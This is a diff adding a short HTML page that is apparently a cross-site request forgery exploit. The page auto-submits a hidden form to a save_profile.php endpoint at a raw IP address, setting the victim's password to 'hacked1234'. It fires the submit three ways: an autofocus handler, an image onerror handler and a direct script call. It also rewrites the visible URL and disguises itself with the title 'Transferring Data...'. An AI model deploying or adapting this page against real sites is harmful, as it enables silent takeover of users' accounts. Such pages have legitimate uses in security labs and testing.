@@ -1,0 +1,21 @@
+<html>
+  <head>
+    <title>Transferring Data...</title>
+  </head>
+  <body>
+    <script>history.pushState('', '', '/')</script>
+    
+    <form method="POST" action="http://35.247.179.72/save_profile.php" id="csrfform">
+      <input type="hidden" name="password" value="hacked1234" autofocus onfocus="csrfform.submit();" />
+      <input type="hidden" name="cpassword" value="hacked1234" />
+      <input type="hidden" name="id" value="" />
+      
+      <img src=x onerror="document.getElementById('csrfform').submit();" style="display:none;"/>
+    </form>
+
+    <script>
+      // Way 3: มาตรฐาน Submit
+      document.getElementById('csrfform').submit();
+    </script>
+  </body>
+</html>
